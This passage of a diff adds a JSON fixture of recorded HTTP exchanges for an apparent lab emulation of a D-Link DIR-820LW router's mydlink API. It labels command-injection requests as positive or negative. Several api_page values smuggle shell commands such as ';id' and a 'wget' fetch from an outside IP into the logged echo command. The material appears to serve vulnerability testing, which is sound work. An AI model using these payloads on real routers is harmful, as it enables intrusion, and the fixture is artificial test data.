+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>reboot</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "667160bd183f972c2c9d49164cd0fc4b0db2c1bb24538673c2e3f66785ea38a6",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=reboot&api_page=x;id",
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name></api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "229f6f37f4a1846033dfcb54ea09946031050f1f1c6b661e883470ecfe773b7e",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name></api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "229f6f37f4a1846033dfcb54ea09946031050f1f1c6b661e883470ecfe773b7e",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=&api_page=x;id",
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>logi</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "9f9e800d651e2301b6752cb889b998b3d2a40c5f1325ca868eb73bed1929c7ee",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=logi&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>logi</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "9f9e800d651e2301b6752cb889b998b3d2a40c5f1325ca868eb73bed1929c7ee",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=logi&api_page=x;id",
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/setstatus.asp?api_name=login&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/setstatus.asp?api_name=login&api_page=x;id",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": "<!DOCTYPE html>\n<html><head><title>myDlink</title></head>\n<body><!-- ncc2 dispatcher entry page. The firmware's markup for this page is not published (the advisory gives the function name, not the file), so a request without api_name is answered with the page and no command is built. --></body></html>\n",
+   "body_sha256": "0d351ad97790b9af291f75e6aff9e754a3f922b765b03d3fb0bb4fbb87e9b7a7",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": "<!DOCTYPE html>\n<html><head><title>myDlink</title></head>\n<body><!-- ncc2 dispatcher entry page. The firmware's markup for this page is not published (the advisory gives the function name, not the file), so a request without api_name is answered with the page and no command is built. --></body></html>\n",
+   "body_sha256": "0d351ad97790b9af291f75e6aff9e754a3f922b765b03d3fb0bb4fbb87e9b7a7",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "api_page": "%22;id%3B",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>%22;id%3B</page><user></user><ncc2_command>echo \";id; &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a4c88f4813d76eade39f520135f66ba98bcdfa12109ff89694dd3613c5bac7ed",
+   "command": "echo \";id; >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "api_page": "\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>\";wget${IFS}http://10.30.0.100:9988/2.txt;\"</page><user></user><ncc2_command>echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a5d65a892149143b9e83a7008818e2c39cc399f96691d46fe2275dfbfe9374a2",
+   "command": "echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>setconfig</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "cde214699f7bf8030742b3e449887e47cba9f26bf7c7ab08bf0d2aaecc5b7043",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 401,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "<!-- ncc2 callback endpoint (callback_ccp_mydlink_api). A POST whose body carries api_name is a dispatch; an empty or unrelated body is answered with this stub. -->\n",
+   "body_sha256": "bef17bc87dd9bebf6fbaee23541ef3e8b53df003ce0c7bab89f3c23b1568a710",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "<!-- ncc2 callback endpoint (callback_ccp_mydlink_api). A POST whose body carries api_name is a dispatch; an empty or unrelated body is answered with this stub. -->\n",
+   "body_sha256": "bef17bc87dd9bebf6fbaee23541ef3e8b53df003ce0c7bab89f3c23b1568a710",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "status": 200,
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "<!DOCTYPE html>\n<html><head><title>D-Link DIR-820LW</title></head>\n<body><h1>D-Link DIR-820LW</h1><p>Wireless router administration</p>\n<p>Lab rendering of the device's root page: the firmware's HTML is not published separately from the MTD image, so this file is the lab's own and is byte-identical on both arms (lab/f5-145717's app/server.php carries the same note about the appliance's real markup).</p></body></html>\n",
+   "body_sha256": "6cb6b8754bdbcb360603afbe09906ac2eb06d84d0d44b34226135cf64cc6cdd0",
+   "group": "positive",
+   "method": "GET",
+   "request": "/",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "<!DOCTYPE html>\n<html><head><title>D-Link DIR-820LW</title></head>\n<body><h1>D-Link DIR-820LW</h1><p>Wireless router administration</p>\n<p>Alias of the root page.</p></body></html>\n",
+   "body_sha256": "879f2127bfd5afbb90b3f8b12bc0fa097cdcd6e8429e967935111cf0a697b071",
+   "group": "positive",
+   "method": "GET",
+   "request": "/index.html",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "not found\n",
+   "body_sha256": "709009e02c8e364113b28205aadde30cce270d709073f28153c85fdc5036c96d",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink.css",
+   "response_headers": {
+    "Content-Type": "text/css",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 404,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "not found\n",
+   "body_sha256": "709009e02c8e364113b28205aadde30cce270d709073f28153c85fdc5036c96d",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 404,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "not found\n",
+   "body_sha256": "709009e02c8e364113b28205aadde30cce270d709073f28153c85fdc5036c96d",
+   "group": "negative",
+   "method": "GET",
+   "request": "/Mydlink/mydlink_api.asp",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 404,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "<!DOCTYPE html>\n<html><head><title>Login</title></head>\n<body>local web UI login (lab rendering)</body></html>\n",
+   "body_sha256": "e289d1e394b2df442a4425c7e40a07708acca86f900f9fa39485832179cb172f",
+   "group": "negative",
+   "method": "GET",
+   "request": "/login.html",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": "not found\n",
+   "body_sha256": "709009e02c8e364113b28205aadde30cce270d709073f28153c85fdc5036c96d",
+   "group": "negative",
+   "method": "GET",
+   "request": "/cgi-bin/test.sh",
+   "response_headers": {
+    "Content-Type": "text/plain",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 404,
+   "variant": "mydlink_dispatcher_surface"
+  }
+ ],
+ "server": "ncc2/1.01ALB12",
+ "static_pages": {
+  "/": [
+   "200",
+   "<!DOCTYPE html>\n<html><head><title>D-Link DIR-820LW</title></head>\n<body><h1>D-Link DIR-820LW</h1><p>Wireless router administration</p>\n<p>Lab rendering of the device's root page: the firmware's HTML is not published separately from the MTD image, so this file is the lab's own and is byte-identical on both arms (lab/f5-145717's app/server.php carries the same note about the appliance's real markup).</p></body></html>\n"
+  ],
+  "/Mydlink/mydlink_api.asp": [
+   "404",
+   "not found\n"
+  ],
+  "/cgi-bin/test.sh": [
+   "404",
+   "not found\n"
+  ],
+  "/index.html": [
+   "200",
+   "<!DOCTYPE html>\n<html><head><title>D-Link DIR-820LW</title></head>\n<body><h1>D-Link DIR-820LW</h1><p>Wireless router administration</p>\n<p>Alias of the root page.</p></body></html>\n"
+  ],
+  "/login.html": [
+   "200",
+   "<!DOCTYPE html>\n<html><head><title>Login</title></head>\n<body>local web UI login (lab rendering)</body></html>\n"
+  ],
+  "/mydlink": [
+   "404",
+   "not found\n"
+  ],
+  "/mydlink.css": [
+   "404",
+   "not found\n"
+  ]
+ },
+ "store_sha256": "a948f38af0eab3ba905d6888e9b3432e3e996f74f49a27ce49a42d2ea45c116f"
+}
